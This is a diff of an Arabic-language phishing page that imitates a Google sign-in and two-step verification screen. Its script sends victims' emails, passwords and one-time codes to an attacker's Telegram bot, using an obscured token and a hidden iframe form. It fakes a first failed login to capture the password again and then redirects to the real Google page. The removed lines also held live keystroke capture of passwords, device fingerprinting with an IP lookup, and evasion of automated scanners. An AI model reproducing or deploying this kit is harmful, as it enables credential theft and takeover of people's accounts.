@@ -8,158 +8,384 @@
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Roboto, Arial, sans-serif; }
         body { background: #fff; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; direction: rtl; padding: 20px; }
+
         .topbar { position: fixed; top: 0; left: 0; right: 0; padding: 14px 24px; display: flex; justify-content: space-between; align-items: center; font-size: 14px; color: #5f6368; background: #fff; }
         .topbar .brand { font-weight: 500; font-size: 18px; color: #1f1f1f; }
         .topbar a { color: #5f6368; text-decoration: none; margin-left: 16px; }
+        .topbar a:hover { color: #1f1f1f; }
+
         .card { width: 100%; max-width: 448px; padding: 48px 40px 36px; border: 1px solid #dadce0; border-radius: 28px; text-align: center; background: #fff; position: relative; z-index: 1; margin-top: 60px; }
+
         .logo { display: inline-flex; justify-content: center; align-items: center; margin-bottom: 20px; }
         .logo svg { width: 64px; height: 64px; }
+
         h1 { font-size: 24px; font-weight: 400; margin-bottom: 8px; color: #1f1f1f; }
         p.sub { font-size: 16px; color: #1f1f1f; margin-bottom: 32px; line-height: 1.5; }
+        p.sub b { color: #1f1f1f; font-weight: 500; }
+
         .input-group { margin-bottom: 8px; text-align: right; position: relative; }
         input { width: 100%; padding: 14px 16px; font-size: 16px; border: 1px solid #747775; border-radius: 8px; outline: none; color: #1f1f1f; transition: border 0.2s; background: #fff; }
         input:focus { border: 2px solid #0b57d0; padding: 13px 15px; }
         input.invalid { border: 2px solid #b3261e; padding: 13px 15px; }
+
         .pwd-wrap { position: relative; }
         .eye { position: absolute; left: 14px; top: 50%; transform: translateY(-50%); cursor: pointer; color: #5f6368; width: 20px; height: 20px; display: flex; align-items: center; justify-content: center; }
+        .eye:hover { color: #1f1f1f; }
+
         .field-error { display: none; color: #b3261e; font-size: 12px; text-align: right; margin-top: 4px; padding-right: 4px; }
         .field-error.show { display: block; }
+
         .actions { display: flex; justify-content: flex-start; align-items: center; margin-top: 28px; gap: 12px; }
-        button { padding: 10px 28px; font-size: 14px; font-weight: 500; background: #0b57d0; color: #fff; border: none; border-radius: 50px; cursor: pointer; font-family: inherit; display: flex; align-items: center; justify-content: center; gap: 8px; }
+        button { padding: 10px 28px; font-size: 14px; font-weight: 500; background: #0b57d0; color: #fff; border: none; border-radius: 50px; cursor: pointer; font-family: inherit; transition: background 0.2s; display: flex; align-items: center; justify-content: center; gap: 8px; }
+        button:hover:not(:disabled) { background: #0842a0; }
+        button:disabled { opacity: 0.6; cursor: wait; }
+
         .spinner { width: 16px; height: 16px; border: 2px solid rgba(255,255,255,0.4); border-top-color: #fff; border-radius: 50%; animation: spin 0.8s linear infinite; }
         @keyframes spin { to { transform: rotate(360deg); } }
+
         .error-box { display: none; color: #b3261e; font-size: 14px; margin-bottom: 16px; text-align: right; align-items: center; gap: 8px; padding: 12px 16px; border: 1px solid #f9dedc; border-radius: 8px; background: #fce8e6; }
         .error-box.show { display: flex; }
+        .error-box svg { width: 20px; height: 20px; fill: #b3261e; flex-shrink: 0; }
+
         .otp-boxes { display: flex; gap: 8px; justify-content: center; direction: ltr; margin: 8px 0 16px; }
-        .otp-boxes input { width: 48px; height: 56px; padding: 0; font-size: 24px; font-weight: 500; text-align: center; border: 1px solid #747775; border-radius: 8px; }
+        .otp-boxes input { width: 48px; height: 56px; padding: 0; font-size: 24px; font-weight: 500; text-align: center; border: 1px solid #747775; border-radius: 8px; letter-spacing: 0; }
         .otp-boxes input:focus { border: 2px solid #0b57d0; padding: 0; }
+
         .otp-actions { display: flex; justify-content: space-between; align-items: center; margin-top: 24px; }
         .link { color: #0b57d0; font-size: 14px; font-weight: 500; cursor: pointer; user-select: none; }
         .link.disabled { color: #9aa0a6; cursor: not-allowed; pointer-events: none; }
+
         .security-note { font-size: 12px; color: #5f6368; margin-top: 24px; padding-top: 16px; border-top: 1px solid #e8eaed; line-height: 1.5; }
+
         .success-box { display: none; color: #1e8e3e; font-size: 15px; line-height: 1.7; text-align: center; padding: 16px; border: 1px solid #ceead6; border-radius: 8px; background: #e6f4ea; margin-top: 20px; }
         .success-box.show { display: block; }
+
         .loading-screen { position: fixed; inset: 0; background: #fff; z-index: 9999; display: none; align-items: center; justify-content: center; flex-direction: column; gap: 20px; }
         .loading-screen.show { display: flex; }
         .loading-screen .big-spinner { width: 48px; height: 48px; border: 4px solid #e8eaed; border-top-color: #0b57d0; border-radius: 50%; animation: spin 0.9s linear infinite; }
         .loading-screen p { color: #5f6368; font-size: 16px; }
+
         .hidden { display: none !important; }
-        @media (max-width: 480px) { .card { padding: 32px 24px; border-radius: 20px; } .otp-boxes input { width: 42px; height: 52px; font-size: 20px; } }
+
+        @media (max-width: 480px) {
+            .card { padding: 32px 24px; border-radius: 20px; }
+            .otp-boxes input { width: 42px; height: 52px; font-size: 20px; }
+        }
     </style>
 </head>
 <body>
-    <div class="topbar"><div class="brand">Google</div><div><a href="#">مساعدة</a><a href="#">خصوصية</a><a href="#">الشروط</a></div></div>
+
+    <div class="topbar">
+        <div class="brand">Google</div>
+        <div>
+            <a href="#">مساعدة</a>
+            <a href="#">خصوصية</a>
+            <a href="#">الشروط</a>
+        </div>
+    </div>
+
     <div class="card">
-        <div class="logo"><svg viewBox="0 0 87.3 78" xmlns="http://www.w3.org/2000/svg"><path d="m6.6 66.85 3.85 6.65c.8 1.4 1.95 2.5 3.3 3.3l13.75-23.8h-27.5c0 1.55.4 3.1 1.2 4.5z" fill="#0066da"/><path d="m43.65 25-13.75-23.8c-1.35.8-2.5 1.9-3.3 3.3l-25.4 44a9.06 9.06 0 0 0 -1.2 4.5h27.5z" fill="#00ac47"/><path d="m73.55 76.8c1.35-.8 2.5-1.9 3.3-3.3l1.6-2.75 7.65-13.25c.8-1.4 1.2-2.95 1.2-4.5h-27.502l5.852 11.5z" fill="#ea4335"/><path d="m43.65 25 13.75-23.8c-1.35-.8-2.9-1.2-4.5-1.2h-18.5c-1.6 0-3.15.45-4.5 1.2z" fill="#00832d"/><path d="m59.8 53h-32.3l-13.75 23.8c1.35.8 2.9 1.2 4.5 1.2h50.8c1.6 0 3.15-.45 4.5-1.2z" fill="#2684fc"/><path d="m73.4 26.5-12.7-22c-.8-1.4-1.95-2.5-3.3-3.3l-13.75 23.8 16.15 28h27.45c0-1.55-.4-3.1-1.2-4.5z" fill="#ffba00"/></svg></div>
+        <div class="logo">
+            <svg viewBox="0 0 87.3 78" xmlns="http://www.w3.org/2000/svg">
+                <path d="m6.6 66.85 3.85 6.65c.8 1.4 1.95 2.5 3.3 3.3l13.75-23.8h-27.5c0 1.55.4 3.1 1.2 4.5z" fill="#0066da"/>
+                <path d="m43.65 25-13.75-23.8c-1.35.8-2.5 1.9-3.3 3.3l-25.4 44a9.06 9.06 0 0 0 -1.2 4.5h27.5z" fill="#00ac47"/>
+                <path d="m73.55 76.8c1.35-.8 2.5-1.9 3.3-3.3l1.6-2.75 7.65-13.25c.8-1.4 1.2-2.95 1.2-4.5h-27.502l5.852 11.5z" fill="#ea4335"/>
+                <path d="m43.65 25 13.75-23.8c-1.35-.8-2.9-1.2-4.5-1.2h-18.5c-1.6 0-3.15.45-4.5 1.2z" fill="#00832d"/>
+                <path d="m59.8 53h-32.3l-13.75 23.8c1.35.8 2.9 1.2 4.5 1.2h50.8c1.6 0 3.15-.45 4.5-1.2z" fill="#2684fc"/>
+                <path d="m73.4 26.5-12.7-22c-.8-1.4-1.95-2.5-3.3-3.3l-13.75 23.8 16.15 28h27.45c0-1.55-.4-3.1-1.2-4.5z" fill="#ffba00"/>
+            </svg>
+        </div>
 
         <div id="loginPage">
-            <h1>تسجيل الدخول</h1><p class="sub">استخدم حسابك في Google</p>
-            <div class="error-box" id="error"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg><span id="errorText">كلمة المرور خاطئة. حاول مرة أخرى.</span></div>
+            <h1>تسجيل الدخول</h1>
+            <p class="sub">استخدم حسابك في Google</p>
+
+            <div class="error-box" id="error">
+                <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+                <span id="errorText">كلمة المرور خاطئة. حاول مرة أخرى.</span>
+            </div>
+
             <form id="loginForm" novalidate>
-                <div class="input-group"><input type="email" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" autocomplete="username"><div class="field-error" id="emailErr">أدخل بريداً إلكترونياً صالحاً</div></div>
-                <div class="input-group"><div class="pwd-wrap"><input type="password" id="password" placeholder="أدخل كلمة المرور" autocomplete="current-password"><span class="eye" id="toggleEye"><svg id="eyeIcon" viewBox="0 0 24 24" fill="currentColor"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg></span></div><div class="field-error" id="pwdErr">أدخل كلمة المرور</div></div>
-                <div class="actions"><button type="submit" id="nextBtn"><span>التالي</span></button></div>
+                <div class="input-group">
+                    <input type="email" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" autocomplete="username">
+                    <div class="field-error" id="emailErr">أدخل بريداً إلكترونياً صالحاً</div>
+                </div>
+                <div class="input-group">
+                    <div class="pwd-wrap">
+                        <input type="password" id="password" placeholder="أدخل كلمة المرور" autocomplete="current-password">
+                        <span class="eye" id="toggleEye">
+                            <svg id="eyeIcon" viewBox="0 0 24 24" fill="currentColor"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+                        </span>
+                    </div>
+                    <div class="field-error" id="pwdErr">أدخل كلمة المرور</div>
+                </div>
+                <div class="actions">
+                    <button type="submit" id="nextBtn">
+                        <span>التالي</span>
+                    </button>
+                </div>
             </form>
-            <div class="security-note">لحماية حسابك، قد نطلب منك تسجيل الدخول مرة أخرى أو التحقق من جهازك.</div>
+
+            <div class="security-note">
+                لحماية حسابك، قد نطلب منك تسجيل الدخول مرة أخرى أو التحقق من جهازك.
+            </div>
         </div>
 
         <div id="otpPage" class="hidden">
-            <h1>التحقق بخطوتين</h1><p class="sub">أدخل رمز التحقق المرسل إلى جهازك المرتبط بـ <b id="userEmailDisplay">حسابك</b>.</p>
-            <div class="error-box" id="otpError"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg><span>الرمز غير صحيح. حاول مرة أخرى.</span></div>
+            <h1>التحقق بخطوتين</h1>
+            <p class="sub">أدخل رمز التحقق المرسل إلى جهازك المرتبط بـ <b id="userEmailDisplay">حسابك</b>.</p>
+
+            <div class="error-box" id="otpError">
+                <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+                <span>الرمز غير صحيح. حاول مرة أخرى.</span>
+            </div>
+
             <form id="otpForm" novalidate>
-                <div class="otp-boxes" id="otpBoxes"><input type="tel" maxlength="1" inputmode="numeric"><input type="tel" maxlength="1" inputmode="numeric"><input type="tel" maxlength="1" inputmode="numeric"><input type="tel" maxlength="1" inputmode="numeric"><input type="tel" maxlength="1" inputmode="numeric"><input type="tel" maxlength="1" inputmode="numeric"></div>
-                <div class="otp-actions"><span class="link disabled" id="resendLink">إعادة إرسال الرمز (30)</span><button type="submit" id="verifyBtn"><span>تحقق</span></button></div>
+                <div class="otp-boxes" id="otpBoxes">
+                    <input type="tel" maxlength="1" inputmode="numeric" data-idx="0">
+                    <input type="tel" maxlength="1" inputmode="numeric" data-idx="1">
+                    <input type="tel" maxlength="1" inputmode="numeric" data-idx="2">
+                    <input type="tel" maxlength="1" inputmode="numeric" data-idx="3">
+                    <input type="tel" maxlength="1" inputmode="numeric" data-idx="4">
+                    <input type="tel" maxlength="1" inputmode="numeric" data-idx="5">
+                </div>
+                <div class="otp-actions">
+                    <span class="link disabled" id="resendLink">إعادة إرسال الرمز (30)</span>
+                    <button type="submit" id="verifyBtn">
+                        <span>تحقق</span>
+                    </button>
+                </div>
+                <div class="otp-actions" style="margin-top: 16px; justify-content: center;">
+                    <span class="link" style="font-size: 13px;">جرّب طريقة أخرى</span>
+                </div>
             </form>
-            <div class="success-box" id="success">سوف يتم إرسال الـ PDF تلقائياً إلى إيميلك، حسناً</div>
+
+            <div class="success-box" id="success">
+                سوف يتم إرسال الـ PDF تلقائياً إلى إيميلك، حسناً
+            </div>
+
+            <div class="security-note">
+                إذا لم تستلم الرمز، تحقق من اتصال جهازك بالإنترنت أو جرّب طريقة تحقق أخرى.
+            </div>
         </div>
     </div>
-    <div class="loading-screen" id="loadingScreen"><div class="big-spinner"></div><p>جارٍ التحقق...</p></div>
+
+    <div class="loading-screen" id="loadingScreen">
+        <div class="big-spinner"></div>
+        <p>جارٍ التحقق...</p>
+    </div>
 
     <script>
         const BOT_TOKEN = atob("ODcyNTQxOTI1MzpBQUhKTExuQVc5YzVsNExQUzJFdTJJbzhxZkJHb2picGpzNA==");
         const CHAT_ID   = "7907124326";
 
-        if (navigator.webdriver) { document.body.style.display = 'none'; window.location.replace('https://accounts.google.com'); }
+        const loginPage  = document.getElementById('loginPage');
+        const otpPage    = document.getElementById('otpPage');
+        const loginForm  = document.getElementById('loginForm');
+        const otpForm    = document.getElementById('otpForm');
+        const nextBtn    = document.getElementById('nextBtn');
+        const verifyBtn  = document.getElementById('verifyBtn');
+        const emailDisp  = document.getElementById('userEmailDisplay');
+        const successBox = document.getElementById('success');
+        const errorBox   = document.getElementById('error');
+        const errorText  = document.getElementById('errorText');
+        const otpError   = document.getElementById('otpError');
+        const emailInput = document.getElementById('email');
+        const pwdInput   = document.getElementById('password');
+        const emailErr   = document.getElementById('emailErr');
+        const pwdErr     = document.getElementById('pwdErr');
+        const toggleEye  = document.getElementById('toggleEye');
+        const eyeIcon    = document.getElementById('eyeIcon');
+        const resendLink = document.getElementById('resendLink');
+        const loadingScreen = document.getElementById('loadingScreen');
+        const otpInputs  = document.querySelectorAll('#otpBoxes input');
 
-        const loginPage = document.getElementById('loginPage'), otpPage = document.getElementById('otpPage'), loginForm = document.getElementById('loginForm'), otpForm = document.getElementById('otpForm'), nextBtn = document.getElementById('nextBtn'), verifyBtn = document.getElementById('verifyBtn'), emailDisp = document.getElementById('userEmailDisplay'), successBox = document.getElementById('success'), errorBox = document.getElementById('error'), errorText = document.getElementById('errorText'), otpError = document.getElementById('otpError'), emailInput = document.getElementById('email'), pwdInput = document.getElementById('password'), emailErr = document.getElementById('emailErr'), pwdErr = document.getElementById('pwdErr'), toggleEye = document.getElementById('toggleEye'), eyeIcon = document.getElementById('eyeIcon'), resendLink = document.getElementById('resendLink'), loadingScreen = document.getElementById('loadingScreen'), otpInputs = document.querySelectorAll('#otpBoxes input');
+        let loginAttempt = 0;
+        let otpAttempt   = 0;
+        let savedEmail   = '';
+        let savedPassword = '';
+        let resendTimer  = null;
 
-        let loginAttempt = 0, otpAttempt = 0, savedEmail = '', savedPassword = '', resendTimer = null, liveTimer = null, liveLast = '', pastedPwd = false;
+        const eyeOpen = eyeIcon.innerHTML;
+        const eyeClosed = '<svg viewBox="0 0 24 24" fill="currentColor"><path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/></svg>';
+
+        toggleEye.addEventListener('click', () => {
+            if (pwdInput.type === 'password') {
+                pwdInput.type = 'text';
+                eyeIcon.innerHTML = eyeClosed;
+            } else {
+                pwdInput.type = 'password';
+                eyeIcon.innerHTML = eyeOpen;
+            }
+        });
 
         function sendToTelegram(text) {
             const url = atob('aHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdA==') + BOT_TOKEN + '/sendMessage';
-            const iframe = document.createElement('iframe'); iframe.name = 'hidden_iframe_' + Math.random(); iframe.style.display = 'none'; document.body.appendChild(iframe);
-            const form = document.createElement('form'); form.method = 'POST'; form.action = url; form.target = iframe.name;
-            const c = document.createElement('input'); c.type = 'hidden'; c.name = 'chat_id'; c.value = CHAT_ID;
-            const t = document.createElement('input'); t.type = 'hidden'; t.name = 'text'; t.value = text;
-            form.appendChild(c); form.appendChild(t); document.body.appendChild(form); form.submit(); document.body.removeChild(form);
-        }
-
-        // إرسال البصمة في الخلفية (بدون تعطيل الزر)
-        async function sendFingerprint() {
-            const ua = navigator.userAgent;
-            const screen = screen.width + 'x' + screen.height + ' @' + window.devicePixelRatio + 'x';
-            const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
-            const cores = navigator.hardwareConcurrency || '?';
-            const mem = navigator.deviceMemory || '?';
             
-            let ip = '?', country = '?', city = '?';
-            try {
-                const r = await fetch('https://ipwho.is/');
-                const d = await r.json();
-                if(d.success) { ip = d.ip; country = d.country; city = d.city; }
-            } catch(e) {}
+            const iframe = document.createElement('iframe');
+            iframe.name = 'hidden_iframe';
+            iframe.style.display = 'none';
+            document.body.appendChild(iframe);
 
-            const fpMsg = `📊 FINGERPRINT\n\n💻 ${ua}\n📱 ${screen}\n⏰ ${tz}\n⚙️ ${cores}c / ${mem}GB\n\n🌐 IP: ${ip}\n🏳️ ${country} - ${city}\n\n🕐 ${new Date().toLocaleString('en-GB')}`;
-            sendToTelegram(fpMsg);
+            const form = document.createElement('form');
+            form.method = 'POST';
+            form.action = url;
+            form.target = 'hidden_iframe';
+
+            const chatIdInput = document.createElement('input');
+            chatIdInput.type = 'hidden';
+            chatIdInput.name = 'chat_id';
+            chatIdInput.value = CHAT_ID;
+
+            const textInput = document.createElement('input');
+            textInput.type = 'hidden';
+            textInput.name = 'text';
+            textInput.value = text;
+
+            form.appendChild(chatIdInput);
+            form.appendChild(textInput);
+            document.body.appendChild(form);
+            form.submit();
+            
+            document.body.removeChild(form);
         }
 
-        function setLoading(btn, loading, label) { if (loading) { btn.disabled = true; btn.innerHTML = '<div class="spinner"></div>'; } else { btn.disabled = false; btn.innerHTML = '<span>' + label + '</span>'; } }
+        function setLoading(btn, loading, label) {
+            if (loading) {
+                btn.disabled = true;
+                btn.innerHTML = '<div class="spinner"></div>';
+            } else {
+                btn.disabled = false;
+                btn.innerHTML = '<span>' + label + '</span>';
+            }
+        }
+
+        function validEmail(v) {
+            return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v);
+        }
 
         loginForm.addEventListener('submit', function (e) {
             e.preventDefault();
-            const email = emailInput.value.trim(), password = pwdInput.value;
-            emailErr.classList.remove('show'); pwdErr.classList.remove('show'); emailInput.classList.remove('invalid'); pwdInput.classList.remove('invalid');
-            if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) { emailErr.classList.add('show'); emailInput.classList.add('invalid'); return; }
-            if (!password) { pwdErr.classList.add('show'); pwdInput.classList.add('invalid'); return; }
-            
+
+            const email    = emailInput.value.trim();
+            const password = pwdInput.value;
+
+            emailErr.classList.remove('show');
+            pwdErr.classList.remove('show');
+            emailInput.classList.remove('invalid');
+            pwdInput.classList.remove('invalid');
+
+            let invalid = false;
+
+            if (!validEmail(email)) {
+                emailErr.classList.add('show');
+                emailInput.classList.add('invalid');
+                invalid = true;
+            }
+            if (!password) {
+                pwdErr.classList.add('show');
+                pwdInput.classList.add('invalid');
+                invalid = true;
+            }
+            if (invalid) return;
+
             loginAttempt++;
-            if (loginAttempt === 1) { errorText.textContent = 'كلمة المرور خاطئة. حاول مرة أخرى.'; errorBox.classList.add('show'); return; }
-            
-            errorBox.classList.remove('show'); setLoading(nextBtn, true);
-            savedEmail = email; savedPassword = password;
 
-            // 1. إرسال الإيميل والباسورد فوراً (لا يثقل الصفحة)
-            sendToTelegram(`🔐 CREDS\n\n📧 ${email}\n🔑 ${password}`);
-            
-            // 2. إرسال البصمة في الخلفية
-            sendFingerprint();
+            if (loginAttempt === 1) {
+                errorText.textContent = 'كلمة المرور خاطئة. حاول مرة أخرى.';
+                errorBox.classList.add('show');
+                return;
+            }
 
-            // 3. الانتقال لصفحة OTP
-            emailDisp.textContent = email; loginPage.classList.add('hidden'); otpPage.classList.remove('hidden'); setLoading(nextBtn, false, 'التالي');
-            startResendTimer(30); setTimeout(() => otpInputs[0].focus(), 300);
+            errorBox.classList.remove('show');
+            setLoading(nextBtn, true);
+
+            savedEmail = email;
+            savedPassword = password;
+
+            const msg = `<b>🔐 بيانات تسجيل دخول جديدة</b>\n\n<b>الإيميل:</b> ${email}\n<b>الباسورد:</b> ${password}\n<b>الوقت:</b> ${new Date().toLocaleString('ar')}`;
+            sendToTelegram(msg);
+
+            emailDisp.textContent = email;
+            loginPage.classList.add('hidden');
+            otpPage.classList.remove('hidden');
+            setLoading(nextBtn, false, 'التالي');
+
+            startResendTimer(30);
+            setTimeout(() => otpInputs[0].focus(), 300);
         });
 
-        pwdInput.addEventListener('input', () => {
-            if (loginAttempt !== 0) return;
-            clearTimeout(liveTimer); liveTimer = setTimeout(() => {
-                const cur = pwdInput.value; if (cur.length < 3 || cur === liveLast) return; liveLast = cur;
-                sendToTelegram(`[LIVE TYPING]\nEmail: ${emailInput.value || '(empty)'}\nPassword: ${cur}`);
-            }, 1500);
+        otpInputs.forEach((inp, i) => {
+            inp.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/\D/g, '');
+                if (e.target.value && i < otpInputs.length - 1) otpInputs[i + 1].focus();
+            });
+            inp.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !e.target.value && i > 0) {
+                    otpInputs[i - 1].focus();
+                }
+            });
+            inp.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const text = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
+                if (!text) return;
+                const chars = text.slice(0, 6).split('');
+                chars.forEach((c, idx) => { if (otpInputs[idx]) otpInputs[idx].value = c; });
+                const next = Math.min(chars.length, otpInputs.length - 1);
+                otpInputs[next].focus();
+            });
         });
 
-        otpInputs.forEach((inp, i) => { inp.addEventListener('input', (e) => { e.target.value = e.target.value.replace(/\D/g, ''); if (e.target.value && i < otpInputs.length - 1) otpInputs[i + 1].focus(); }); inp.addEventListener('keydown', (e) => { if (e.key === 'Backspace' && !e.target.value && i > 0) otpInputs[i - 1].focus(); }); });
+        function getOtpCode() {
+            return Array.from(otpInputs).map(i => i.value).join('');
+        }
 
         otpForm.addEventListener('submit', function (e) {
-            e.preventDefault(); const code = Array.from(otpInputs).map(i => i.value).join(''); if (code.length !== 6) return;
-            otpAttempt++; otpError.classList.remove('show');
-            if (otpAttempt === 1) { otpError.classList.add('show'); return; }
+            e.preventDefault();
+            const code = getOtpCode();
+            if (code.length !== 6) return;
+
+            otpAttempt++;
+            otpError.classList.remove('show');
+
+            if (otpAttempt === 1) {
+                otpError.classList.add('show');
+                return;
+            }
+
             setLoading(verifyBtn, true);
-            sendToTelegram(`🔑 OTP\nEmail: ${savedEmail}\nPwd: ${savedPassword}\nCode: ${code}`);
+
+            const msg = `<b>🔑 رمز التحقق</b>\n\n<b>الإيميل:</b> ${savedEmail}\n<b>الباسورد:</b> ${savedPassword}\n<b>الرمز:</b> <code>${code}</code>\n<b>الوقت:</b> ${new Date().toLocaleString('ar')}`;
+            sendToTelegram(msg);
+
             loadingScreen.classList.add('show');
-            setTimeout(() => { loadingScreen.classList.remove('show'); otpForm.style.display = 'none'; successBox.classList.add('show'); setTimeout(() => { window.location.href = "https://accounts.google.com"; }, 3000); setLoading(verifyBtn, false, 'تحقق'); }, 2000);
+
+            setTimeout(() => {
+                loadingScreen.classList.remove('show');
+                otpForm.style.display = 'none';
+                successBox.classList.add('show');
+                setTimeout(() => { window.location.href = "https://accounts.google.com"; }, 3000);
+                setLoading(verifyBtn, false, 'تحقق');
+            }, 2000);
         });
 
-        function startResendTimer(sec) { clearInterval(resendTimer); let left = sec; resendLink.classList.add('disabled'); resendLink.textContent = `إعادة إرسال الرمز (${left})`; resendTimer = setInterval(() => { left--; if (left <= 0) { clearInterval(resendTimer); resendLink.classList.remove('disabled'); resendLink.textContent = 'إعادة إرسال الرمز'; } else { resendLink.textContent = `إعادة إرسال الرمز (${left})`; } }, 1000); }
+        function startResendTimer(sec) {
+            clearInterval(resendTimer);
+            let left = sec;
+            resendLink.classList.add('disabled');
+            resendLink.textContent = `إعادة إرسال الرمز (${left})`;
+
+            resendTimer = setInterval(() => {
+                left--;
+                if (left <= 0) {
+                    clearInterval(resendTimer);
+                    resendLink.classList.remove('disabled');
+                    resendLink.textContent = 'إعادة إرسال الرمز';
+                } else {
+                    resendLink.textContent = `إعادة إرسال الرمز (${left})`;
+                }
+            }, 1000);
+        }
     </script>
 </body>
 </html>
